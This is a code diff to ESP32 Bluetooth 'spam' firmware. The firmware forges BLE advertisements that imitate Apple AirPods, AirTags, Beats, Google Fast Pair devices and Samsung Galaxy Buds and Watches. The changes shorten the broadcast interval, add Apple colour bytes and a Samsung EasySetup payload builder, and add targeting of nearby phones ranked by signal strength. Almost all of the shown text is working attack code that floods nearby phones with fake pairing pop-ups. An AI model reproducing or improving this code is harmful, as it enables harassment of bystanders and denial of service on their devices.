@@ -18,7 +18,7 @@
 #include <stdio.h>
 #include <string.h>
 
-#define BLE_PAYLOAD_MS 400
+#define BLE_PAYLOAD_MS 50
 #define BLE_APPLE_COUNT (sizeof(s_apple_models) / sizeof(s_apple_models[0]))
 #define BLE_ANDROID_COUNT (sizeof(s_android_models) / sizeof(s_android_models[0]))
 #define BLE_AUTO_COUNT (sizeof(s_auto_models) / sizeof(s_auto_models[0]))
@@ -45,107 +45,95 @@ typedef struct {
     const char *name;
 } fastpair_model_t;
 
+static const uint8_t colors_white[] = {0x00};
+static const uint8_t colors_airpods_max[] = {0x00, 0x02, 0x03, 0x0f, 0x11};
+static const uint8_t colors_beats_flex[] = {0x00, 0x01};
+static const uint8_t colors_beats_solo_3[] = {0x00, 0x01, 0x06, 0x07, 0x08, 0x09, 0x0e, 0x0f, 0x12, 0x13, 0x14, 0x15, 0x1d, 0x20, 0x21, 0x22, 0x23, 0x25, 0x2a, 0x2e, 0x3d, 0x3e, 0x3f, 0x40, 0x5b, 0x5c};
+static const uint8_t colors_powerbeats_3[] = {0x00, 0x01, 0x0b, 0x0c, 0x0d, 0x12, 0x13, 0x14, 0x15, 0x17};
+static const uint8_t colors_powerbeats_pro[] = {0x00, 0x02, 0x03, 0x04, 0x05, 0x06, 0x0b, 0x0d};
+static const uint8_t colors_beats_solo_pro[] = {0x00, 0x01};
+static const uint8_t colors_beats_studio_buds[] = {0x00, 0x01, 0x02, 0x03, 0x04, 0x06};
+static const uint8_t colors_beats_x[] = {0x00, 0x01, 0x02, 0x05, 0x1d, 0x25};
+static const uint8_t colors_beats_studio_3[] = {0x00, 0x01, 0x02, 0x03, 0x18, 0x19, 0x25, 0x26, 0x27, 0x28, 0x29, 0x42, 0x43};
+static const uint8_t colors_beats_studio_pro[] = {0x00, 0x01};
+static const uint8_t colors_beats_fit_pro[] = {0x00, 0x01, 0x02, 0x03, 0x04, 0x05, 0x06, 0x07, 0x08, 0x09};
+static const uint8_t colors_beats_studio_buds_plus[] = {0x00, 0x01, 0x02, 0x03, 0x04};
+static const uint8_t colors_beats_new[] = {0x00, 0x01, 0x02, 0x03, 0x04};
+
+#define COLOR_COUNT(a) (sizeof(a) / sizeof((a)[0]))
+
 typedef struct {
     const char *name;
     uint16_t device_id;
+    const uint8_t *colors;
+    uint8_t color_count;
 } apple_model_t;
 
 static const apple_model_t s_apple_models[] = {
-    {"AirPods Pro", 0x0E20},
-    {"AirPods Pro 2nd Gen", 0x1420},
-    {"AirPods Pro 2nd Gen USB-C", 0x2420},
-    {"AirPods 4 ANC", 0x2820},
-    {"AirPods 4", 0x2920},
-    {"AirPods Max USB-C", 0x2B20},
-    {"Beats Powerbeats Pro 2", 0x2C20},
-    {"Beats Solo 3", 0x0620},
-    {"AirPods Max", 0x0A20},
-    {"Beats Flex", 0x1020},
-    {"AirTag", 0x0055},
-    {"Hermes AirTag", 0x0030},
-    {"AirPods", 0x0220},
-    {"AirPods 2nd Gen", 0x0F20},
-    {"AirPods 3rd Gen", 0x1320},
-    {"Powerbeats 3", 0x0320},
-    {"Powerbeats Pro", 0x0B20},
-    {"Beats Solo Pro", 0x0C20},
-    {"Beats Studio Buds", 0x1120},
-    {"Beats X", 0x0520},
-    {"Beats Studio 3", 0x0920},
-    {"Beats Studio Pro", 0x1720},
-    {"Beats Fit Pro", 0x1220},
-    {"Beats Studio Buds+", 0x1620},
-    {"Beats Solo 4", 0x2520},
-    {"Beats Solo Buds", 0x2620},
-    {"Powerbeats Fit", 0x2F20},
+    {"AirPods Pro", 0x0E20, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods Pro 2nd Gen", 0x1420, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods Pro 2nd Gen USB-C", 0x2420, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods 4 ANC", 0x2820, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods 4", 0x2920, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods Max USB-C", 0x2B20, colors_airpods_max, COLOR_COUNT(colors_airpods_max)},
+    {"Beats Powerbeats Pro 2", 0x2C20, colors_beats_new, COLOR_COUNT(colors_beats_new)},
+    {"Beats Solo 3", 0x0620, colors_beats_solo_3, COLOR_COUNT(colors_beats_solo_3)},
+    {"AirPods Max", 0x0A20, colors_airpods_max, COLOR_COUNT(colors_airpods_max)},
+    {"Beats Flex", 0x1020, colors_beats_flex, COLOR_COUNT(colors_beats_flex)},
+    {"AirTag", 0x0055, colors_white, COLOR_COUNT(colors_white)},
+    {"Hermes AirTag", 0x0030, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods", 0x0220, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods 2nd Gen", 0x0F20, colors_white, COLOR_COUNT(colors_white)},
+    {"AirPods 3rd Gen", 0x1320, colors_white, COLOR_COUNT(colors_white)},
+    {"Powerbeats 3", 0x0320, colors_powerbeats_3, COLOR_COUNT(colors_powerbeats_3)},
+    {"Powerbeats Pro", 0x0B20, colors_powerbeats_pro, COLOR_COUNT(colors_powerbeats_pro)},
+    {"Beats Solo Pro", 0x0C20, colors_beats_solo_pro, COLOR_COUNT(colors_beats_solo_pro)},
+    {"Beats Studio Buds", 0x1120, colors_beats_studio_buds, COLOR_COUNT(colors_beats_studio_buds)},
+    {"Beats X", 0x0520, colors_beats_x, COLOR_COUNT(colors_beats_x)},
+    {"Beats Studio 3", 0x0920, colors_beats_studio_3, COLOR_COUNT(colors_beats_studio_3)},
+    {"Beats Studio Pro", 0x1720, colors_beats_studio_pro, COLOR_COUNT(colors_beats_studio_pro)},
+    {"Beats Fit Pro", 0x1220, colors_beats_fit_pro, COLOR_COUNT(colors_beats_fit_pro)},
+    {"Beats Studio Buds+", 0x1620, colors_beats_studio_buds_plus, COLOR_COUNT(colors_beats_studio_buds_plus)},
+    {"Beats Solo 4", 0x2520, colors_beats_new, COLOR_COUNT(colors_beats_new)},
+    {"Beats Solo Buds", 0x2620, colors_beats_new, COLOR_COUNT(colors_beats_new)},
+    {"Powerbeats Fit", 0x2F20, colors_beats_new, COLOR_COUNT(colors_beats_new)},
 };
 
 static const fastpair_model_t s_android_models[] = {
-    {0x000006, "Google Pixel Buds"},
-    {0x060000, "Pixel Buds 2"},
-    {0x92BBBD, "Pixel Buds"},
-    {0x0582FD, "Pixel Buds"},
-    {0x8B66AB, "Pixel Buds A"},
-    {0x9ADB11, "Pixel Buds Pro"},
-    {0xC8E228, "Pixel Buds Pro"},
-    {0xD87A3E, "Pixel Buds Pro"},
-    {0x567679, "Pixel Buds Pro"},
+    {0x000007, "Android Auto"},
+    {0x070000, "Android Auto 2"},
+    {0x000008, "Foocorp Foophones"},
+    {0x080000, "Foocorp Foophones 2"},
+    {0x000009, "Test Android TV"},
+    {0x090000, "Test Android TV 2"},
     {0x00000B, "Google Gphones"},
     {0x0B0000, "Google Gphones 2"},
     {0x0C0000, "Google Gphones 3"},
     {0x00000C, "Pixel Transfer"},
-    {0x989D0A, "Pixel 2 Setup"},
-    {0xE64CC6, "Pixel 3 XL Setup"},
+    {0x000006, "Google Pixel Buds"},
+    {0x060000, "Pixel Buds 2"},
     {0x000048, "Fast Pair Phones"},
     {0x000049, "Fast Pair Phones 3"},
+    {0x989D0A, "Pixel 2 Setup"},
+    {0xE64CC6, "Pixel 3 XL Setup"},
+    {0x00000A, "Anti-Spoof Test"},
+    {0x0A0000, "Anti-Spoof Test 2"},
+    {0x00000D, "Test 00000D"},
+    {0x000035, "Test 000035"},
+    {0x350000, "Test 000035 2"},
+    {0x92BBBD, "Pixel Buds"},
+    {0x9ADB11, "Pixel Buds Pro"},
+    {0xC8E228, "Pixel Buds Pro"},
+    {0xD87A3E, "Pixel Buds Pro"},
+    {0x567679, "Pixel Buds Pro"},
+    {0x0582FD, "Pixel Buds"},
+    {0x8B66AB, "Pixel Buds A"},
     {0x0577B1, "Galaxy S23 Ultra"},
-    {0x05A9BC, "Galaxy S20+"},
     {0x06AE20, "Galaxy S21 5G"},
-    {0x99F098, "Galaxy S22 Ultra"},
-    {0x9D7D42, "Galaxy S20"},
-    {0x89BAD5, "Galaxy A23 5G"},
-    {0xE4E457, "Galaxy S20 5G"},
-    {0x8E1996, "Galaxy A24 5G"},
-    {0x915CFA, "Galaxy A14"},
-    {0x8D16EA, "Galaxy M14 5G"},
-    {0xA8CAAD, "Galaxy F04"},
     {0xCD8256, "Bose NC 700"},
-    {0x0000F0, "Bose QC35 II"},
-    {0xA7E52B, "Bose NC700"},
-    {0x5BACD6, "Bose QC Ultra Buds"},
-    {0x821F66, "JBL Flip 6"},
-    {0x071C74, "JBL Flip 6"},
-    {0x5BE3D4, "JBL Flip 6"},
-    {0xF52494, "JBL Buds Pro"},
-    {0x718FA4, "JBL Live 300TWS"},
-    {0x0002F0, "JBL Everest 110"},
-    {0x04AFB8, "JBL Tune 720BT"},
-    {0x0F232A, "JBL Tune Buds"},
-    {0x91C813, "JBL Tune770NC"},
-    {0x02DD4F, "JBL Tune770NC"},
     {0xD446A7, "Sony XM5"},
-    {0x2D7A23, "Sony WF-1000XM4"},
-    {0x5C7CDC, "Sony WH-1000XM5"},
-    {0x8A8F23, "Sony WF-1000XM5"},
-    {0x01EEB4, "Sony WH-1000XM4"},
-    {0x058D08, "Sony WH-1000XM4"},
-    {0x0E30C3, "Razer Hammerhead"},
-    {0x72EF8D, "Razer Hammerhead X"},
-    {0x00AA48, "Jabra Elite 2"},
-    {0x8B0A91, "Jabra Elite 5"},
-    {0xDAD3A6, "Jabra Elite 10"},
-    {0xC79B91, "Jabra Evolve2 75"},
-    {0x008F7D, "Soundcore Glow Mini"},
-    {0x06D8FC, "Liberty 4 NC"},
+    {0x821F66, "JBL Flip 6"},
     {0x00A168, "boAt Airdopes 621"},
-    {0x6B8C65, "oraimo FreePods 4"},
-    {0xA8845A, "oraimo FreePods 4"},
-    {0xE6E8B8, "POCO Pods"},
-    {0x9D00A6, "Urbanears Juno"},
-    {0xDF4B02, "Sony SRS-XB13"},
-    {0x20330C, "Sony SRS-XB33"},
-    {0x8B5A7B, "TicWatch Pro 3"},
-    {0x6AD226, "TicWatch Pro 3"},
 };
 
 static const fastpair_model_t s_auto_models[] = {
@@ -195,6 +183,8 @@ static ble_addr_t s_target_addr;
 static uint32_t s_action_pos;
 static uint32_t s_pp_pos;
 static uint32_t s_apple_mix;
+static uint32_t s_fp_pos;
+static uint32_t s_ss_pos;
 
 static const struct ble_gap_adv_params s_adv_params = {
     .conn_mode = BLE_GAP_CONN_MODE_UND,
@@ -245,7 +235,8 @@ static int build_apple_proximity_pair(uint8_t *out, char *name, size_t name_len)
     static const uint8_t prefixes[] = {0x07, 0x01, 0x05};
     const uint32_t pos = s_pp_pos++;
     const apple_model_t *m = &s_apple_models[pos % BLE_APPLE_COUNT];
-    const uint8_t prefix = prefixes[(pos / BLE_APPLE_COUNT) % (sizeof(prefixes) / sizeof(prefixes[0]))];
+    const uint8_t prefix = prefixes[(pos / BLE_APPLE_COUNT) % 3];
+    const uint8_t color = m->colors[(pos / (3 * BLE_APPLE_COUNT)) % m->color_count];
 
     out[0] = 0x1e;
     out[1] = 0xff;
@@ -258,7 +249,7 @@ static int build_apple_proximity_pair(uint8_t *out, char *name, size_t name_len)
     out[8] = (uint8_t)(m->device_id & 0xff);
     out[9] = 0x55;
     esp_fill_random(&out[10], 3);
-    out[13] = 0x00;
+    out[13] = color;
     out[14] = 0x00;
     esp_fill_random(&out[15], 16);
 
@@ -381,7 +372,7 @@ static int build_fastpair_payload(ble_spam_mode_t mode, uint8_t *out, char *name
         count = ANDROID_COUNT;
     }
 
-    const fastpair_model_t *m = &models[esp_random() % (uint32_t)count];
+    const fastpair_model_t *m = &models[s_fp_pos++ % (uint32_t)count];
     uint32_t model = m->model;
     out[0] = 3;
     out[1] = 0x03;
@@ -401,6 +392,78 @@ static int build_fastpair_payload(ble_spam_mode_t mode, uint8_t *out, char *name
     return 14;
 }
 
+static int build_samsung_easysetup(uint8_t *out, char *name, size_t name_len, uint32_t pos)
+{
+    static const uint32_t buds_models[] = {
+        0xEE7A0C, 0x9D1700, 0x39EA48, 0xA7C62C, 0x850116, 0x3D8F41,
+        0x3B6D02, 0xAE063C, 0xB8B905, 0xEAAA17, 0xD30704, 0x9DB006,
+        0x101F1A, 0x859608, 0x8E4503, 0x2C6740, 0x3F6718, 0x42C519,
+        0xAE073A, 0x011716,
+    };
+    static const uint8_t watch_models[] = {
+        0x1A, 0x01, 0x02, 0x03, 0x04, 0x05, 0x06, 0x07, 0x08, 0x09,
+        0x0A, 0x0B, 0x0C, 0x11, 0x12, 0x13, 0x14, 0x15, 0x16, 0x17,
+        0x18, 0xE4, 0xE5, 0x1B, 0x1C, 0x1D, 0x1E, 0x20, 0xEC, 0xEF,
+    };
+    uint8_t i = 0;
+
+    if ((pos & 1) == 0) {
+        const uint32_t model = buds_models[(pos / 2) % (sizeof(buds_models) / sizeof(buds_models[0]))];
+        out[i++] = 27;
+        out[i++] = 0xFF;
+        out[i++] = 0x75;
+        out[i++] = 0x00;
+        out[i++] = 0x42;
+        out[i++] = 0x09;
+        out[i++] = 0x81;
+        out[i++] = 0x02;
+        out[i++] = 0x14;
+        out[i++] = 0x15;
+        out[i++] = 0x03;
+        out[i++] = 0x21;
+        out[i++] = 0x01;
+        out[i++] = 0x09;
+        out[i++] = (uint8_t)((model >> 16) & 0xFF);
+        out[i++] = (uint8_t)((model >> 8) & 0xFF);
+        out[i++] = 0x01;
+        out[i++] = (uint8_t)(model & 0xFF);
+        out[i++] = 0x06;
+        out[i++] = 0x3C;
+        out[i++] = 0x94;
+        out[i++] = 0x8E;
+        out[i++] = 0x00;
+        out[i++] = 0x00;
+        out[i++] = 0x00;
+        out[i++] = 0x00;
+        out[i++] = 0xC7;
+        out[i++] = 0x00;
+        out[i++] = 16;
+        out[i++] = 0xFF;
+        out[i++] = 0x75;
+        snprintf(name, name_len, "Galaxy Buds");
+        return i;
+    }
+
+    const uint8_t model = watch_models[(pos / 2) % (sizeof(watch_models) / sizeof(watch_models[0]))];
+    out[i++] = 14;
+    out[i++] = 0xFF;
+    out[i++] = 0x75;
+    out[i++] = 0x00;
+    out[i++] = 0x01;
+    out[i++] = 0x00;
+    out[i++] = 0x02;
+    out[i++] = 0x00;
+    out[i++] = 0x01;
+    out[i++] = 0x01;
+    out[i++] = 0xFF;
+    out[i++] = 0x00;
+    out[i++] = 0x00;
+    out[i++] = 0x43;
+    out[i++] = model;
+    snprintf(name, name_len, "Galaxy Watch");
+    return i;
+}
+
 static int build_payload(ble_spam_mode_t mode, uint8_t *out, char *name, size_t name_len)
 {
     if (mode == BLE_MODE_APPLE) {
@@ -408,6 +471,9 @@ static int build_payload(ble_spam_mode_t mode, uint8_t *out, char *name, size_t 
     }
     if (mode == BLE_MODE_IPHONE) {
         return build_iphone_payload(out, name, name_len);
+    }
+    if (mode == BLE_MODE_ANDROID) {
+        return build_samsung_easysetup(out, name, name_len, s_ss_pos++);
     }
     return build_fastpair_payload(mode, out, name, name_len);
 }
@@ -440,6 +506,8 @@ static void spam_task(void *arg)
     uint8_t payload[31];
     char name[24];
     static const uint8_t adv_flags[] = {0x02, 0x01, 0x06};
+    const bool fixed_addr = targeted || s_mode == BLE_MODE_APPLE || s_mode == BLE_MODE_IPHONE;
+    bool addr_set = false;
 
     while (s_run) {
         if (!s_ble_ready || s_paused) {
@@ -477,7 +545,13 @@ static void spam_task(void *arg)
             len = build_payload(s_mode, payload, name, sizeof(name));
         }
 
-        int rc = set_random_addr();
+        int rc = 0;
+        if (!fixed_addr || !addr_set) {
+            rc = set_random_addr();
+            if (rc == 0) {
+                addr_set = true;
+            }
+        }
         struct ble_gap_adv_params params = s_adv_params;
         if (rc == 0 && targeted) {
             rc = ble_gap_adv_set_data(adv_flags, sizeof(adv_flags));
@@ -505,7 +579,13 @@ static void spam_task(void *arg)
             ESP_LOGW(TAG, "adv failed: %d", rc);
         }
 
-        vTaskDelay(pdMS_TO_TICKS(BLE_PAYLOAD_MS));
+        uint32_t dwell_ms = BLE_PAYLOAD_MS;
+        if (targeted || s_mode == BLE_MODE_APPLE || s_mode == BLE_MODE_IPHONE) {
+            dwell_ms = 400;
+        } else if (s_mode == BLE_MODE_ANDROID || s_mode == BLE_MODE_AUTO) {
+            dwell_ms = 100;
+        }
+        vTaskDelay(pdMS_TO_TICKS(dwell_ms));
     }
 
     if (adv_on) {
@@ -630,6 +710,19 @@ static void parse_scan_data(const uint8_t *data, uint8_t len, bool *nearby, char
     }
 }
 
+static void sort_candidates(void)
+{
+    for (int i = 1; i < s_cand_count; i++) {
+        ble_candidate_t key = s_cands[i];
+        int j = i - 1;
+        while (j >= 0 && s_cands[j].rssi < key.rssi) {
+            s_cands[j + 1] = s_cands[j];
+            j--;
+        }
+        s_cands[j + 1] = key;
+    }
+}
+
 static int ble_scan_event(struct ble_gap_event *event, void *arg)
 {
     (void)arg;
@@ -672,6 +765,9 @@ static int ble_scan_event(struct ble_gap_event *event, void *arg)
         return 0;
     }
     if (event->type == BLE_GAP_EVENT_DISC_COMPLETE) {
+        portENTER_CRITICAL(&s_mux);
+        sort_candidates();
+        portEXIT_CRITICAL(&s_mux);
         s_scanning = false;
         s_scan_done = true;
     }
@@ -711,11 +807,11 @@ static void begin_scan(void)
 
 static void format_candidate_line(const ble_candidate_t *c, int idx, char *out, size_t outlen)
 {
-    char label[12];
+    char label[16];
     if (c->name[0]) {
         snprintf(label, sizeof(label), "%.10s", c->name);
     } else {
-        snprintf(label, sizeof(label), "Apple%02X%02X", c->addr.val[0], c->addr.val[1]);
+        snprintf(label, sizeof(label), "iPhone %d", (idx % 99) + 1);
     }
     snprintf(out, outlen, "%d %s %ddB", idx + 1, label, (int)c->rssi);
 }
@@ -856,6 +952,8 @@ static void start_spam(ble_spam_mode_t mode, bool targeted, const ble_addr_t *ta
     s_action_pos = 0;
     s_pp_pos = 0;
     s_apple_mix = 0;
+    s_fp_pos = 0;
+    s_ss_pos = 0;
     s_view = BLE_VIEW_SPAM;
 
     draw_status();
